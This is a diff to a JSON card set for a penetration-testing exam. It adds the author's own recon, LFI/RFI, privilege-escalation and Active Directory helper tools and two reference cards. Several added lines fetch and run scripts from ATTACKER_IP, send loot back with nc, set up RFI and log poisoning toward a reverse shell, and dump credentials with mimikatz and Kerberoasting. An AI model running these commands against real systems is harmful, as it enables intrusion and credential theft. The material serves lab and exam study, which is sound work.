@@ -472,6 +472,10 @@
    {
     "cmd": "rustscan -a $IP --ulimit 5000 -- -sCV",
     "explanation": "RustScan finds the open ports quickly and hands them to nmap for -sCV in one pass"
+   },
+   {
+    "cmd": "markscan scan -t $IP --exam",
+    "explanation": "Your own staged scan: discovery, top-1000, full, then -sCV on what answered, ending in the ranked next command per service"
    }
   ],
   "links": [
@@ -6465,6 +6469,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "webrecon -t http://$IP/ --mode full --exam",
+    "explanation": "Your own crawler: fingerprint, paths, JavaScript, then the ranked attack vectors with a command each. Run it beside the manual steps, not instead of them"
+   },
+   {
     "cmd": "mkdir -p scans && nikto -h <PROTO>://$IP:<PORT> -maxtime 300 -nointeractive -o scans/nikto-<PORT>.txt",
     "explanation": "WHEN you want it running in the background: start it, then work the directory brute by hand while it finishes"
    },
@@ -6489,6 +6497,12 @@
    {
     "cmd": "openssl s_client -connect $IP:443 </dev/null 2>/dev/null | openssl x509 -noout -subject -ext subjectAltName",
     "explanation": "On HTTPS: pull hostnames from the TLS cert (CN + SANs) — free vhost/domain names. Add them to /etc/hosts"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-tool-webrecon",
+    "label": "WebRecon, LFIRecon, markprobe"
    }
   ]
  },
@@ -6854,6 +6868,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --auto",
+    "explanation": "Your own LFI chain on the parameter you found: traversal with bypasses, wrappers, log poisoning, RCE confirmation. Put FUZZ where the file name goes"
+   },
+   {
     "cmd": "curl http://$IP/page.php?file=../../../etc/shadow",
     "explanation": "Read shadow file — crack hashes if readable",
     "note": "/etc/shadow is readable only by root, so a failure here says nothing about the LFI itself."
@@ -6872,11 +6890,21 @@
     "cmd": "curl http://$IP/page.php?file=../../../proc/self/environ",
     "explanation": "Read environment variables — may leak credentials or paths",
     "note": "/proc/self/environ is frequently unreadable on current configurations, especially under php-fpm. A blank result is not evidence against the LFI."
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --wrappers",
+    "explanation": "php://filter source read of the page and the config files, decoded and saved"
    }
   ],
   "conditional": {
    "when": "a parameter looks like it names a file or page - file=, page=, template=, lang=, include=, view= - or a request renders different content depending on a path-like value"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v4-tool-webrecon",
+    "label": "LFIRecon flags"
+   }
+  ]
  },
  {
   "id": "v3-sa-17",
@@ -6965,6 +6993,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --rfi --lhost ATTACKER_IP",
+    "explanation": "Your own tool: checks allow_url_include then tries http, ftp and SMB includes served from Kali"
+   },
    {
     "cmd": "impacket-smbserver share . -smb2support",
     "explanation": "Start SMB server on attacker for SMB-based RFI (Windows targets)",
@@ -11183,6 +11215,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "markprobe -u 'http://$IP/page?id=FUZZ' -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt",
+    "explanation": "Your own response-diff tamper: only the values that changed the response are printed. Tamper one field at a time"
+   },
+   {
     "cmd": "arjun -u http://$IP/api/endpoint -m POST -d '{}'",
     "explanation": "Arjun against a JSON or POST endpoint, which is a different parameter space from the query string"
    },
@@ -11199,6 +11235,10 @@
    {
     "id": "v8-web-burp",
     "label": "edit the request in Burp (see Burp task)"
+   },
+   {
+    "id": "v4-tool-webrecon",
+    "label": "markprobe"
    }
   ]
  },
@@ -12085,6 +12125,10 @@
    {
     "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/linpeas-output.txt",
     "explanation": "Fetch LinPEAS to /tmp, run it, and keep the output in a file. The saved copy is the point: LinPEAS prints far more than fits in a scrollback buffer"
+   },
+   {
+    "cmd": "nc -w 3 ATTACKER_IP 9001 < /tmp/linpeas-output.txt",
+    "explanation": "On the target, after the run: send the saved output back. Kali listens first with the next command; then ls -lh the file on Kali to check the size before you read it"
    }
   ],
   "links": [
@@ -12162,8 +12206,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "peasread linpeas-output.txt",
-    "explanation": "[KALI] Copy the saved file back first (scp, or nc), then read it with your own parser. CHECK THESE FIRST lists the usual ways up with the next command; kernel CVEs come last; it also writes a clean text file and an offline HTML report"
+    "cmd": "mkdir -p ~/evil && nc -lvnp 9001 > ~/evil/linpeas-output.txt",
+    "explanation": "[KALI] Listener for the transfer, run before the target-side nc. Writes the file where the next step reads it"
+   },
+   {
+    "cmd": "cd ~/evil && peasread linpeas-output.txt && xdg-open linpeas-output.html",
+    "explanation": "[KALI] Read it with your parser: CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. It writes the clean text, JSON and an offline HTML report beside the capture; peasread replaces peas2json.py and json2html.py"
    },
    {
     "cmd": "cat /etc/group; groups; id",
@@ -12184,6 +12232,10 @@
    {
     "cmd": "curl -s http://ATTACKER_IP/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
     "explanation": "No wget on the target, or nothing may touch disk but the output: runs linPEAS straight from your server"
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam",
+    "explanation": "Your own privesc enumeration beside linPEAS: confidence tiers and the GTFOBins payload per hit. Staged in ~/serve already"
    }
   ],
   "seeAlso": [
@@ -16953,6 +17005,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
+    "explanation": "Your own evidence tracker: records the flag, takes the screenshot, and markreport status shows what is still missing"
+   },
+   {
     "cmd": "cat /home/*/local.txt && whoami && hostname",
     "explanation": "Linux low-privilege flag. Capture this before attempting escalation, since escalation can break the box",
     "note": "Prints no IP address - add ip addr show before screenshotting, or the shot is incomplete."
@@ -16982,6 +17038,10 @@
     "id": "v3-exam-3",
     "title": "Proof & Screenshot Requirements",
     "why": "what the exam guide requires a proof screenshot to show"
+   },
+   {
+    "id": "v4-tool-markkit",
+    "label": "markreport"
    }
   ]
  },
@@ -20060,9 +20120,19 @@
     "cmd": "nxc_plus -t $DC_IP -u user -p 'password' -d domain.local",
     "explanation": "nxc_plus runs Kerberoasting, AS-REP roasting and the delegation check together from one domain credential",
     "note": "nxc_plus is your own wrapper, not a stock Kali package — see its own card. Everything in the preferred path above is stock."
+   },
+   {
+    "cmd": "powershell -ep bypass -f markroast.ps1 -Auto -Scope all",
+    "explanation": "Your own wizard on top of Rubeus.exe (under C:\\Tools): roasts every SPN account, splits RC4 and AES hashes by hashcat mode, prints the crack command"
    }
   ],
-  "priority": 2
+  "priority": 2,
+  "seeAlso": [
+   {
+    "id": "v4-tool-markkit",
+    "label": "markroast / markad"
+   }
+  ]
  },
  {
   "id": "v3-ad-4",
@@ -21963,9 +22033,19 @@
     "cmd": "sekurlsa::tickets /export",
     "explanation": "[WIN · mimikatz] Export every Kerberos ticket in memory to .kirbi files in the working directory. Local admin with debug privilege is enough",
     "note": "Writes files to disk in the current directory. Look for a ticket belonging to a more privileged account than yours."
+   },
+   {
+    "cmd": "powershell -ep bypass -f markkatz.ps1 -Auto -Module all",
+    "explanation": "Your own wizard on top of mimikatz.exe: LSASS, SAM and DPAPI into per-user tables instead of the wall of text"
    }
   ],
-  "priority": 6
+  "priority": 6,
+  "seeAlso": [
+   {
+    "id": "v4-tool-markkit",
+    "label": "markkatz"
+   }
+  ]
  },
  {
   "id": "v4-ad-14-localpriv",
@@ -22229,6 +22309,10 @@
   "interpretation": "Almost everything here pulls from Kali to the target, which is the direction exam networks allow; scp is the exception and it needs credentials and inbound SSH. Decide by what the target has and what the network permits, and use your own HTTP server log as the diagnostic: no request logged means egress or the wrong address, a logged request with no file on the target means a write problem. The write problems are the ones people miss — /tmp is sometimes mounted noexec, so a downloaded tool refuses to run even though the transfer worked, and /dev/shm or the user's home directory is the usual fix. Remember chmod +x, since nothing in the transfer sets it. Use port 80 or 443 if 8080 is blocked, and prefer HTTP over the netcat method whenever you can, because netcat gives you no indication of whether the file arrived whole.",
   "alternatives": [
    {
+    "cmd": "markserve serve --port 80 --upload",
+    "explanation": "Your own transfer hub: serves ~/serve, takes uploads, logs each transfer. markserve cheatsheet prints the fetch one-liner per OS with your IP in it"
+   },
+   {
     "cmd": "curl http://ATTACKER_IP/tool -o /tmp/tool && chmod +x /tmp/tool",
     "explanation": "Runs on the TARGET. Same direction, for a box with curl but no wget"
    },
@@ -22254,6 +22338,12 @@
    {
     "cmd": "cd /home/mark/evil && python3 -m http.server 80",
     "explanation": "Runs on KALI. Serve the ~/evil directory, which holds linpeas.sh, nc.exe, agent.exe and the rest"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-tool-markkit",
+    "label": "mark* toolkit"
    }
   ]
  },
@@ -23189,6 +23279,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "marktunnel plan --pivot $IP --subnet $SUBNET",
+    "explanation": "Your own tool prints the paired ligolo-ng commands for this pivot, then marktunnel verify proves the tunnel forwards"
+   },
+   {
     "cmd": "clip ipconfig /all",
     "explanation": "[CLIP→WIN] FIRST: does this host have two or more NICs? Only a dual-homed box can pivot"
    },
@@ -23258,6 +23352,10 @@
     "id": "v3-ad-8",
     "title": "Pivoting with Ligolo-ng",
     "why": "the short version, in the AD lateral-movement flow"
+   },
+   {
+    "id": "v4-tool-markkit",
+    "label": "marktunnel"
    }
   ]
  },
@@ -25761,6 +25859,158 @@
   "tools": [],
   "install": "Not on PATH: run it by path from ~/Marksploit.",
   "mine": true
+ },
+ {
+  "id": "v4-tool-webrecon",
+  "phase": "Reference: Tools",
+  "title": "WebRecon, LFIRecon, markprobe — my web tooling",
+  "env": "kali",
+  "kind": "reference",
+  "description": "Three of your own tools for the web surface. WebRecon crawls and fingerprints a site and ranks which attack is likely, with the command to run. LFIRecon works one parameter: traversal with encodings and WAF bypass, PHP wrappers, blind LFI, sessions, log poisoning, /proc fd, RFI, upload-to-LFI, then confirms RCE. markprobe is Intruder in the terminal: it tampers one field, diffs the responses and flags the ones that changed. None of them exploits on its own.",
+  "objective": "Know the three invocations without reading the help: webrecon on a bare URL, lfirecon on a URL with FUZZ in it, markprobe on a form.",
+  "install": "On this Kali as ~/.local/bin/webrecon (from ~/WebRecon), lfirecon (the single-file ~/LFIRecon/LFIRecon_monolithic.py; the package form is missing crawl_fuzz.py and does not start) and markprobe (from ~/Markroast/markprobe). Cloned from your GitHub on 2026-12-04.",
+  "commands": [
+   {
+    "cmd": "webrecon -t http://$IP/ --mode full --exam",
+    "explanation": "Crawl, fingerprint, JavaScript and path scan, then the top vectors with the direct attack command for each. --mode quick is passive only; add --proxy http://127.0.0.1:8080 to see it all in Burp"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --auto",
+    "explanation": "Full chain on one parameter: traversal with encodings and WAF bypass, wrappers, /proc/net, privesc file reads, fd scan, log poisoning. Mark the injection point with FUZZ, or end the URL in = and it is inferred"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --wrappers --no-auto-source",
+    "explanation": "php://filter source disclosure of the page and the usual config files, base64-decoded and saved to disk"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' -l /var/log/apache2/access.log --lhost ATTACKER_IP --lport 443",
+    "explanation": "Log poisoning against a log you confirmed readable: injects the User-Agent canary, confirms execution, then offers the reverse shell with your listener filled in"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "markprobe -u http://$IP/login -X POST --data 'user=admin&pass=FUZZ' -w /usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt",
+    "explanation": "Baselines a junk value, sends every payload into FUZZ and reports only the responses whose length, status or redirect changed. Auth bypass, IDOR and logic bugs; --csrf refetches a token per request"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --rfi --lhost ATTACKER_IP",
+    "explanation": "RFI: http, ftp and SMB vectors after an allow_url_include check, serving the include from Kali"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --blind",
+    "explanation": "Blind LFI: size, status and line deltas against a missing-file baseline when nothing is reflected"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --upload-lfi",
+    "explanation": "Upload to LFI: probes the usual upload directories, image, zip and phar bypasses, then triggers the include"
+   },
+   {
+    "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --cookie 'PHPSESSID=<COOKIE>' --sessions",
+    "explanation": "Read the PHP session file and test whether you control a value in it, which is the quieter poisoning route"
+   },
+   {
+    "cmd": "webrecon -t http://$IP/ --wizard",
+    "explanation": "Guided mode, when you would rather be asked than remember the flags"
+   },
+   {
+    "cmd": "markprobe -u 'http://$IP/account?id=FUZZ' -w <(seq 1 200)",
+    "explanation": "IDOR sweep: numeric ids as the payload list, a changed response length is another user's record"
+   }
+  ],
+  "expected": "webrecon prints a ranked vector list (LFI, SQLi, upload, CMDi) with signals and a command per vector. lfirecon prints one line per confirmed file with the payload that worked, and locks the bypass prefix for the later steps. markprobe prints only the payloads whose response differed from the baseline.",
+  "interpretation": "These rank and print; you run what they print, which keeps them exam-legal and keeps you in control. A HIGH from lfirecon is a file read with the exact payload, not a guess: paste it into the LFI card's chain. A single changed response from markprobe is the thing to open in Burp Repeater. None of this replaces reading the page yourself.",
+  "links": [
+   {
+    "label": "LFIRecon",
+    "url": "https://github.com/SoulReap3r/LFIRecon"
+   },
+   {
+    "label": "WebRecon",
+    "url": "https://github.com/SoulReap3r/WebRecon"
+   }
+  ],
+  "tools": [
+   "webrecon",
+   "lfirecon",
+   "markprobe"
+  ]
+ },
+ {
+  "id": "v4-tool-markkit",
+  "phase": "Reference: Tools",
+  "title": "mark* toolkit — markscan, markserve, marktunnel, markpeas, markroast, markkatz, markad, markreport",
+  "env": "kali",
+  "kind": "reference",
+  "description": "Your own toolkit from the Markroast repo: every tool enumerates, ranks and prints the exact next command, none exploits. markscan stages nmap and hands off; markserve is the transfer hub with a transfer log; marktunnel prints paired pivot commands and proves the tunnel forwards; markpeas is Linux privesc with confidence tiers; markroast, markkatz and markad are PowerShell wizards on top of the real Rubeus and mimikatz; markreport tracks flags, screenshots and the report.",
+  "objective": "Know which of the eight does what, and the one invocation each, so the kit is used on the day rather than remembered afterwards.",
+  "install": "On this Kali as ~/.local/bin/markscan, markserve, marktunnel, markpeas, markreport (from ~/Markroast, stdlib only). The target-side files are staged in ~/serve: markpeas.py, markroast.ps1, markkatz.ps1 and markad-standalone.ps1 (one file, Rubeus and mimikatz supplied by you under C:\\Tools). markpeas-win.ps1 is referenced by the README but is not in the repo. Cloned 2026-12-04.",
+  "commands": [
+   {
+    "cmd": "markscan scan -t $IP --exam && markscan suggest -t $IP",
+    "explanation": "Staged nmap (discovery, top-1000, -p-, -sCV) then the ranked next command per service, handing off to nxc_plus, searchmap and the tools below"
+   },
+   {
+    "cmd": "markserve serve --port 80 --upload",
+    "explanation": "The transfer hub: serves ~/serve (needs sudo for 80), accepts uploads so loot comes back, logs every transfer with the time. markserve cheatsheet --os windows --file winPEASx64.exe prints the download one-liner with your IP filled in"
+   },
+   {
+    "cmd": "marktunnel plan --pivot $IP --subnet $SUBNET && marktunnel verify --port 1080 --sweep $SUBNET",
+    "explanation": "Paired attacker and target commands for ligolo-ng, chisel, ssh or plink, the proxychains config, then proof that the SOCKS tunnel actually reaches the inside subnet"
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam --lhost ATTACKER_IP",
+    "explanation": "On the Linux target: privesc enumeration with confidence tiers and the GTFOBins payload for each hit. --auto because a reverse shell has no TTY"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "powershell -ep bypass -f markad-standalone.ps1 -Auto -Wordlist rockyou.txt",
+    "explanation": "On the Windows target with Rubeus.exe and mimikatz.exe under C:\\Tools: Kerberoast, AS-REP, then LSASS, SAM, DPAPI and DCSync if admin, with hashes split per hashcat mode and the crack command printed. -Man prints the raw Rubeus and mimikatz commands and runs nothing"
+   },
+   {
+    "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof && markreport status",
+    "explanation": "Record the flag, capture the screenshot, see what is still missing evidence. markreport render --pdf at the end"
+   },
+   {
+    "cmd": "powershell -ep bypass -f markroast.ps1 -Auto -Scope all",
+    "explanation": "Kerberoast and AS-REP only, any domain user, no admin: RC4 and AES hashes into separate files by hashcat mode"
+   },
+   {
+    "cmd": "powershell -ep bypass -f markkatz.ps1 -Auto -Module all",
+    "explanation": "Local admin: mimikatz LSASS, SAM and DPAPI dumps reformatted into per-user tables"
+   },
+   {
+    "cmd": "marktunnel proxychains --port 1080 --write",
+    "explanation": "Write /etc/proxychains4.conf for the tunnel port and validate it"
+   },
+   {
+    "cmd": "markserve inventory && markscan tools",
+    "explanation": "Before the exam: which payloads are staged in the serving folder and which scanning tools this Kali has"
+   },
+   {
+    "cmd": "markreport import -m $HOSTNAME && markreport step -m $HOSTNAME 'exact command that worked'",
+    "explanation": "Pull findings the other tools wrote to ~/loot/<target>.json and append a reproducible step"
+   }
+  ],
+  "expected": "Each tool prints a ranked list ending in a literal command to copy. markserve shows one log line per transfer. marktunnel verify ends with a reachable-host count for the sweep.",
+  "interpretation": "The kit is the glue, not the attack: nmap, nxc, Rubeus, mimikatz and hashcat do the work, these tell you which to run next and keep the evidence trail. If a tool prints a command that does not match the Atlas card, the card wins; tell me and I will fix the tool.",
+  "links": [
+   {
+    "label": "Markroast (mark* toolkit)",
+    "url": "https://github.com/SoulReap3r/Markroast"
+   },
+   {
+    "label": "markad",
+    "url": "https://github.com/SoulReap3r/markad"
+   }
+  ],
+  "tools": [
+   "markscan",
+   "markserve",
+   "marktunnel",
+   "markpeas",
+   "markreport"
+  ]
  },
  {
   "id": "v4-tool-nmap",
